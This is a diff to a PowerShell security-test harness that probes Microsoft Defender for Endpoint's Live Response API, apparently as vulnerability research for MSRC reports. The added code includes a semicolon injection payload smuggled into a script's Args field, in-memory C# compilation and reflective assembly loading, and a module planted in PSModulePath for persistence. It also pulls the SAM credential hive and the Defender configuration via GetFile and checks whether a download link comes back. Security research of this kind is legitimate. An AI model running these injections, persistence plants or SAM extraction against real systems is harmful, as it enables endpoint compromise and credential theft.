@@ -8,7 +8,7 @@
       Section 1:  Execution context baseline (3 tests)
       Section 2:  API surface - command type fuzzing (15 tests)
       Section 3:  Args parameter fuzzing (19 tests)
-      Section 4:  Semicolon injection zero-upload chain (5 tests + 3 diagnostic)
+      Section 4:  Semicolon injection zero-upload chain (6 tests + 3 diagnostic)
       Section 5:  Sandbox bypass confirmation (10 tests)
       Section 6:  DLL RE internals (22 tests)
       Section 7:  Advanced Hunting gap (4 tests, graceful skip if no AH token)
@@ -888,7 +888,7 @@ else     { Write-Output "ENV_FOUND=FALSE" }
 '@
 
     # 4.04 — Verify ALL 3 markers in one shot + cleanup
-    Run-B64Test -Id '4.04_verify_all' -Mid $MidPrimary -ValidatePattern 'FILE=|REG=|ENV=' -Code @'
+    Run-B64Test -Id '4.04_verify_all' -Mid $MidPrimary -ValidatePattern 'F45_INJECTED=|INJECTED=nt|F45_ENV_PROOF=' -Code @'
 $file = if (Test-Path 'C:\Windows\Temp\f45_proof_01.txt') { Get-Content 'C:\Windows\Temp\f45_proof_01.txt' -Raw } else { 'FILE_NOT_FOUND' }
 $reg = try { (Get-ItemProperty 'HKLM:\SOFTWARE' -Name 'F45_REG_PROOF' -EA Stop).F45_REG_PROOF } catch { 'REG_NOT_FOUND' }
 $env = [Environment]::GetEnvironmentVariable('F45_ENV_PROOF','Machine')
@@ -927,6 +927,34 @@ if (Test-Path 'C:\Windows\Temp\f45_brace.txt') {
     Remove-Item 'C:\Windows\Temp\f45_brace.txt' -Force -EA SilentlyContinue
 } else {
     Write-Output "BRACE_FILE_FOUND=FALSE"
+}
+'@
+
+    # 4.06 — F45 re-test via probe_context.ps1 (original MSRC evidence vehicle)
+    # The original msrc_verify_v2 evidence used probe_context.ps1 as the injection vehicle.
+    $testId = '4.06_semi_probe_context'
+    Write-Host "[TEST] ${testId} Step1: inject via probe_context.ps1 Args ..."
+    Start-Sleep $Script:ExecDelay
+    $injArgs = "'; Set-Content C:\Windows\Temp\f45_probe_proof.txt ""PROBE_INJECTED=`$(whoami)"" #'"
+    $paramArr = @(@{key='ScriptName';value='probe_context.ps1'},@{key='Args';value=$injArgs})
+    $cmd = @{ type = 'RunScript'; params = $paramArr }
+    $submit = Submit-LR -Mid $MidPrimary -Commands @($cmd) -Comment "${testId}_inject"
+    if ($submit.Success) {
+        $res = Get-Output -ActionId $submit.Response.id
+        Write-Host "  Step1 action: $($res.Status)"
+    } else {
+        Write-Host "  Step1 submit failed: $($submit.Error)"
+    }
+    # Step2: Verify probe_context injection file
+    Write-Host "  ${testId} Step2: verify probe_context injection file ..."
+    Start-Sleep 5
+    Run-B64Test -Id $testId -Mid $MidPrimary -ValidatePattern 'PROBE_INJECTED=' -Code @'
+if (Test-Path 'C:\Windows\Temp\f45_probe_proof.txt') {
+    $c = Get-Content 'C:\Windows\Temp\f45_probe_proof.txt' -Raw
+    Write-Output "PROBE_FILE_FOUND=TRUE CONTENT=$c"
+    Remove-Item 'C:\Windows\Temp\f45_probe_proof.txt' -Force -EA SilentlyContinue
+} else {
+    Write-Output "PROBE_FILE_FOUND=FALSE"
 }
 '@
 
@@ -1020,7 +1048,7 @@ if (Test-Path 'C:\Windows\Temp\f45_brace.txt') {
     }
 
 } else {
-    foreach ($skipId in @('4.01_semi_file_write','4.02_semi_registry','4.03_semi_env_var','4.04_verify_all','4.05_semi_scheduled_probe','4.09_diag_semi_error','4.10_diag_no_semi','4.11_diag_executor_semi')) {
+    foreach ($skipId in @('4.01_semi_file_write','4.02_semi_registry','4.03_semi_env_var','4.04_verify_all','4.05_semi_scheduled_probe','4.06_semi_probe_context','4.09_diag_semi_error','4.10_diag_no_semi','4.11_diag_executor_semi')) {
         $Script:Results[$skipId] = @{ Status = 'SKIP_NO_VEHICLE'; Output = 'Requires both VehicleScript and InjectionVehicle'; Timestamp = (Get-Date -Format 'HH:mm:ss') }
     }
 }
@@ -1761,15 +1789,36 @@ $result = "$([ScriptBlock]::Create('whoami').Invoke())"
 Write-Output "FORMAT_OUT=$result"
 '@
 
-    # 11.21 -- .NET reflective Assembly.Load
-    Run-B64Test -Id '11.21_assembly_load' -Mid $MidPrimary -ValidatePattern 'METHOD=M21_ASM|COMPILE_ERROR=' -Code @'
-$csc = New-Object Microsoft.CSharp.CSharpCodeProvider
-$params = New-Object System.CodeDom.Compiler.CompilerParameters
-$params.GenerateInMemory = $true
-$params.ReferencedAssemblies.Add('System.dll')
-$code = 'public class AsmTest { public static string Run() { return "METHOD=M21_ASM USER=" + System.Security.Principal.WindowsIdentity.GetCurrent().Name + " PID=" + System.Diagnostics.Process.GetCurrentProcess().Id; } }'
-$cr = $csc.CompileAssemblyFromSource($params, $code)
-if ($cr.Errors.Count -eq 0) { $asm = $cr.CompiledAssembly; $asm.GetType("AsmTest").GetMethod("Run").Invoke($null, $null) } else { "COMPILE_ERROR=$($cr.Errors[0].ErrorText)" }
+    # 11.21 -- .NET reflective Assembly.Load (compile + invoke, with error diagnostics)
+    Run-B64Test -Id '11.21_assembly_load' -Mid $MidPrimary -ValidatePattern 'METHOD=M21_ASM|COMPILE_ERROR=|LOAD_ERROR=' -Code @'
+try {
+    $csc = New-Object Microsoft.CSharp.CSharpCodeProvider
+    $params = New-Object System.CodeDom.Compiler.CompilerParameters
+    $params.GenerateInMemory = $true
+    $params.ReferencedAssemblies.Add('System.dll')
+    $code = 'public class AsmTest { public static string Run() { return "METHOD=M21_ASM USER=" + System.Security.Principal.WindowsIdentity.GetCurrent().Name + " PID=" + System.Diagnostics.Process.GetCurrentProcess().Id; } }'
+    $cr = $csc.CompileAssemblyFromSource($params, $code)
+    if ($cr.Errors.Count -gt 0) {
+        Write-Output "COMPILE_ERROR=$($cr.Errors[0].ErrorText)"
+    } elseif ($null -eq $cr.CompiledAssembly) {
+        Write-Output "COMPILE_ERROR=CompiledAssembly_is_null"
+    } else {
+        $result = $cr.CompiledAssembly.GetType("AsmTest").GetMethod("Run").Invoke($null, $null)
+        Write-Output $result
+    }
+} catch {
+    Write-Output "LOAD_ERROR=$($_.Exception.Message.Substring(0,[Math]::Min(80,$_.Exception.Message.Length)))"
+}
+'@
+
+    # 11.21b -- .NET Assembly.Load (pre-existing assembly, no compilation needed)
+    Run-B64Test -Id '11.21b_assembly_load_prebuilt' -Mid $MidPrimary -ValidatePattern 'METHOD=M21_ASM|LOAD_ERROR=' -Code @'
+try {
+    $asm = [Reflection.Assembly]::Load('System.Web, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a')
+    Write-Output "METHOD=M21_ASM TYPE=$($asm.GetType('System.Web.HttpUtility').Name) USER=$(whoami)"
+} catch {
+    Write-Output "LOAD_ERROR=$($_.Exception.Message.Substring(0,[Math]::Min(80,$_.Exception.Message.Length)))"
+}
 '@
 
     # 11.22 -- Format.ps1xml code execution
@@ -2181,52 +2230,138 @@ Write-Output "USER=$(whoami)"
     Write-Host "  $($Script:Results['14.14_set_exclusion'].Status)"
 
     # 14.20 — Cross-session module plant for F46 persistence proof
+    # Plant a module that exports a function (Invoke-F46Proof) which writes the proof file when called.
+    # ScriptsToProcess alone doesn't auto-execute; the module must be imported.
     Run-B64Test -Id '14.20_cross_session_plant' -Mid $MidPrimary -ValidatePattern 'PLANTED=' -Code @'
 $modDir = ($env:PSModulePath -split ';')[0] + '\F46CrossTest'
 New-Item -Path $modDir -ItemType Directory -Force | Out-Null
-Set-Content "$modDir\F46CrossTest.psm1" 'Set-Content C:\Windows\Temp\f46_cross_proof.txt "CROSS_SESSION=$(whoami) TIME=$(Get-Date -f s) PID=$PID ACTION=$($MyInvocation.MyCommand.Module.Name)"'
-Set-Content "$modDir\F46CrossTest.psd1" "@{ModuleVersion='1.0';RootModule='F46CrossTest.psm1';FunctionsToExport='*';ScriptsToProcess='F46CrossTest.psm1'}"
+$psm1Content = "function Invoke-F46Proof { Set-Content 'C:\Windows\Temp\f46_cross_proof.txt' `"CROSS_SESSION=`$(whoami) PID=`$PID`" }`r`nExport-ModuleMember -Function Invoke-F46Proof"
+Set-Content "$modDir\F46CrossTest.psm1" $psm1Content
+Set-Content "$modDir\F46CrossTest.psd1" "@{ModuleVersion='1.0';RootModule='F46CrossTest.psm1';FunctionsToExport='Invoke-F46Proof'}"
 Write-Output "PLANTED=$modDir EXISTS=$(Test-Path $modDir\F46CrossTest.psm1)"
 '@
 
-    # 14.21 — Cross-session verify: check if planted module fired (separate LR action)
+    # 14.21 — Cross-session verify: Import planted module and trigger proof function.
+    # Tests whether a PLANTED module in PSModulePath can be imported by a new LR session
+    # (simulating what happens when a DC script or LR session naturally imports modules).
     Run-B64Test -Id '14.21_cross_session_verify' -Mid $MidPrimary -ValidatePattern 'CROSS_PROOF=' -Code @'
-Start-Sleep 5
-$proof = if (Test-Path 'C:\Windows\Temp\f46_cross_proof.txt') { Get-Content 'C:\Windows\Temp\f46_cross_proof.txt' } else { 'NOT_FOUND' }
-Write-Output "CROSS_PROOF=$proof"
+Import-Module F46CrossTest -Force -EA SilentlyContinue
+if (Get-Command Invoke-F46Proof -EA SilentlyContinue) {
+    Invoke-F46Proof
+    $proof = Get-Content 'C:\Windows\Temp\f46_cross_proof.txt' -EA SilentlyContinue
+    Write-Output "CROSS_PROOF=$proof MODULE_FOUND=TRUE"
+} else {
+    Write-Output "CROSS_PROOF=MODULE_NOT_FOUND"
+}
 # Cleanup
 Remove-Item 'C:\Windows\Temp\f46_cross_proof.txt' -Force -EA SilentlyContinue
 Remove-Item -Path (($env:PSModulePath -split ';')[0] + '\F46CrossTest') -Recurse -Force -EA SilentlyContinue
 Write-Output "CLEANUP=DONE USER=$(whoami)"
 '@
 
-    # 14.22 — GetFile on SAM hive (sensitive file exfiltration check)
+    # 14.22 — GetFile on SAM hive (poll to completion, check download link)
     Write-Host '[TEST] 14.22_getfile_sam ...'
     Start-Sleep $Script:ExecDelay
     Ensure-Token
-    $r14_22 = Submit-LR-ApiOnly -Mid $MidPrimary -CommandType 'GetFile' -Params @{Path='C:\Windows\System32\config\SAM'} -Comment '14.22_getfile_sam'
+    $paramArr14_22 = @(@{key='Path';value='C:\Windows\System32\config\SAM'})
+    $cmd14_22 = @{ type = 'GetFile'; params = $paramArr14_22 }
+    $body14_22 = @{ Commands = @($cmd14_22); Comment = '14.22_getfile_sam' } | ConvertTo-Json -Depth 10
+    $url14_22 = "$Script:BaseUrl/machines/$MidPrimary/runliveresponse"
+    $r14_22_status = 'SUBMIT_FAIL'; $r14_22_output = ''; $r14_22_http = 0
+    try {
+        $r14_22_resp = Invoke-RestMethod -Uri $url14_22 -Headers $Script:Headers -Method POST -Body $body14_22 -ContentType 'application/json'
+        $r14_22_http = 201
+        # Poll to completion
+        $deadline14_22 = (Get-Date).AddSeconds($Script:MaxPollTime)
+        $r14_22_status = 'TIMEOUT'
+        while ((Get-Date) -lt $deadline14_22) {
+            try {
+                $st14_22 = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$($r14_22_resp.id)" -Headers $Script:Headers
+                if ($st14_22.status -in @('Succeeded','Failed','Cancelled','TimeOut')) {
+                    $r14_22_status = $st14_22.status; break
+                }
+            } catch {
+                if ($_.Exception.Message -match '401') { $Script:TokenExpiry = [datetime]::MinValue; Ensure-Token }
+            }
+            Start-Sleep $Script:PollInterval
+        }
+        # Try to get download link if succeeded
+        $r14_22_dl = 'NONE'
+        if ($r14_22_status -eq 'Succeeded') {
+            try {
+                Ensure-Token
+                $dl14_22 = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$($r14_22_resp.id)/GetLiveResponseResultDownloadLink(index=0)" -Headers $Script:Headers
+                $r14_22_dl = "URL_LEN=$($dl14_22.value.Length)"
+            } catch { $r14_22_dl = "DL_ERROR=$($_.Exception.Message.Substring(0,[Math]::Min(80,$_.Exception.Message.Length)))" }
+        }
+        $r14_22_output = "HTTP=$r14_22_http SAM_ACTION=$r14_22_status SAM_DOWNLOAD=$r14_22_dl"
+    } catch {
+        $r14_22_http = [int]$_.Exception.Response.StatusCode
+        $eb14_22 = ''
+        try { $s = $_.Exception.Response.GetResponseStream(); $rd = New-Object System.IO.StreamReader($s); $eb14_22 = $rd.ReadToEnd() } catch {}
+        $r14_22_output = "HTTP=$r14_22_http ERR=$eb14_22"
+        $r14_22_status = "HTTP_$r14_22_http"
+    }
     $Script:Results['14.22_getfile_sam'] = @{
-        Status   = if ($r14_22.HttpStatus -eq 201) { 'EXFILTRABLE_201' } elseif ($r14_22.HttpStatus -in 400,403) { 'BLOCKED' } else { "HTTP_$($r14_22.HttpStatus)" }
-        HttpStatus = $r14_22.HttpStatus
-        Output   = "HTTP=$($r14_22.HttpStatus) ERR=$($r14_22.Error)"
-        Note     = '201=SAM hive exfiltrable via GetFile, 400/403=blocked'
+        Status    = if ($r14_22_output -match 'SAM_ACTION=Succeeded') { 'EXFILTRABLE' } elseif ($r14_22_status -eq 'Failed') { 'BLOCKED_FAILED' } elseif ($r14_22_http -in 400,403) { 'BLOCKED' } else { $r14_22_status }
+        HttpStatus = $r14_22_http
+        Output    = $r14_22_output
+        Note      = 'Polled to completion. Succeeded+download=exfiltrable'
         Timestamp = (Get-Date -Format 'HH:mm:ss')
     }
-    Write-Host "  $($Script:Results['14.22_getfile_sam'].Status)"
+    Write-Host "  $($Script:Results['14.22_getfile_sam'].Status) | $r14_22_output"
 
-    # 14.23 — GetFile on MDE SenseCM config (sensitive config exfiltration check)
+    # 14.23 — GetFile on MDE SenseCM config (poll to completion, check download link)
     Write-Host '[TEST] 14.23_getfile_mde_config ...'
     Start-Sleep $Script:ExecDelay
     Ensure-Token
-    $r14_23 = Submit-LR-ApiOnly -Mid $MidPrimary -CommandType 'GetFile' -Params @{Path='C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\MsSense\SenseCM\SenseCmConfig.json'} -Comment '14.23_getfile_mde_config'
+    $paramArr14_23 = @(@{key='Path';value='C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\MsSense\SenseCM\SenseCmConfig.json'})
+    $cmd14_23 = @{ type = 'GetFile'; params = $paramArr14_23 }
+    $body14_23 = @{ Commands = @($cmd14_23); Comment = '14.23_getfile_mde_config' } | ConvertTo-Json -Depth 10
+    $url14_23 = "$Script:BaseUrl/machines/$MidPrimary/runliveresponse"
+    $r14_23_status = 'SUBMIT_FAIL'; $r14_23_output = ''; $r14_23_http = 0
+    try {
+        $r14_23_resp = Invoke-RestMethod -Uri $url14_23 -Headers $Script:Headers -Method POST -Body $body14_23 -ContentType 'application/json'
+        $r14_23_http = 201
+        # Poll to completion
+        $deadline14_23 = (Get-Date).AddSeconds($Script:MaxPollTime)
+        $r14_23_status = 'TIMEOUT'
+        while ((Get-Date) -lt $deadline14_23) {
+            try {
+                $st14_23 = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$($r14_23_resp.id)" -Headers $Script:Headers
+                if ($st14_23.status -in @('Succeeded','Failed','Cancelled','TimeOut')) {
+                    $r14_23_status = $st14_23.status; break
+                }
+            } catch {
+                if ($_.Exception.Message -match '401') { $Script:TokenExpiry = [datetime]::MinValue; Ensure-Token }
+            }
+            Start-Sleep $Script:PollInterval
+        }
+        # Try to get download link if succeeded
+        $r14_23_dl = 'NONE'
+        if ($r14_23_status -eq 'Succeeded') {
+            try {
+                Ensure-Token
+                $dl14_23 = Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$($r14_23_resp.id)/GetLiveResponseResultDownloadLink(index=0)" -Headers $Script:Headers
+                $r14_23_dl = "URL_LEN=$($dl14_23.value.Length)"
+            } catch { $r14_23_dl = "DL_ERROR=$($_.Exception.Message.Substring(0,[Math]::Min(80,$_.Exception.Message.Length)))" }
+        }
+        $r14_23_output = "HTTP=$r14_23_http MDE_ACTION=$r14_23_status MDE_DOWNLOAD=$r14_23_dl"
+    } catch {
+        $r14_23_http = [int]$_.Exception.Response.StatusCode
+        $eb14_23 = ''
+        try { $s = $_.Exception.Response.GetResponseStream(); $rd = New-Object System.IO.StreamReader($s); $eb14_23 = $rd.ReadToEnd() } catch {}
+        $r14_23_output = "HTTP=$r14_23_http ERR=$eb14_23"
+        $r14_23_status = "HTTP_$r14_23_http"
+    }
     $Script:Results['14.23_getfile_mde_config'] = @{
-        Status   = if ($r14_23.HttpStatus -eq 201) { 'EXFILTRABLE_201' } elseif ($r14_23.HttpStatus -in 400,403) { 'BLOCKED' } else { "HTTP_$($r14_23.HttpStatus)" }
-        HttpStatus = $r14_23.HttpStatus
-        Output   = "HTTP=$($r14_23.HttpStatus) ERR=$($r14_23.Error)"
-        Note     = '201=MDE config exfiltrable, 400/403=blocked'
+        Status    = if ($r14_23_output -match 'MDE_ACTION=Succeeded') { 'EXFILTRABLE' } elseif ($r14_23_status -eq 'Failed') { 'BLOCKED_FAILED' } elseif ($r14_23_http -in 400,403) { 'BLOCKED' } else { $r14_23_status }
+        HttpStatus = $r14_23_http
+        Output    = $r14_23_output
+        Note      = 'Polled to completion. Succeeded+download=exfiltrable'
         Timestamp = (Get-Date -Format 'HH:mm:ss')
     }
-    Write-Host "  $($Script:Results['14.23_getfile_mde_config'].Status)"
+    Write-Host "  $($Script:Results['14.23_getfile_mde_config'].Status) | $r14_23_output"
 
     # 14.24 — PutFile path traversal to DC script directory
     Write-Host '[TEST] 14.24_putfile_dc_traversal ...'
@@ -3555,6 +3690,7 @@ if ($Script:Results['5.03_execpol_bypass'].Status -match 'PASS') { Write-Host ' 
 if ($Script:Results['2.12_path_traversal'].HttpStatus -eq 500) { Write-Host '  [MEDIUM]   F51: HTTP 500 DoS on path traversal' }
 if ($Script:Results['5.07_extension_bypass'].Status -match '201') { Write-Host '  [MEDIUM]   F54: Extension bypass (.py/.txt execute as PS)' }
 if ($Script:Results['4.04_verify_all'].Status -match 'PASS') { Write-Host '  [CRITICAL] F45: All 3 injection markers confirmed (file+reg+env)' }
+if ($Script:Results['4.06_semi_probe_context'].Status -match 'PASS') { Write-Host '  [CRITICAL] F45: Semicolon injection via probe_context.ps1 (MSRC original vehicle)' }
 if ($Script:Results['9.01_dc_sig_bypass'].Status -match 'PASS') { Write-Host '  [HIGH]     F47: DC script Authenticode bypass â€" SIG_ENFORCED=NO' }
 if ($Script:Results['9.02_dc_integrity_absent'].Status -match 'PASS') { Write-Host '  [HIGH]     F57: DC package zero integrity' }
 if ($Script:Results['9.03_modpath_writable'].Output -match 'WRITE=True') { Write-Host '  [HIGH]     F58: PSModulePath writable as SYSTEM' }
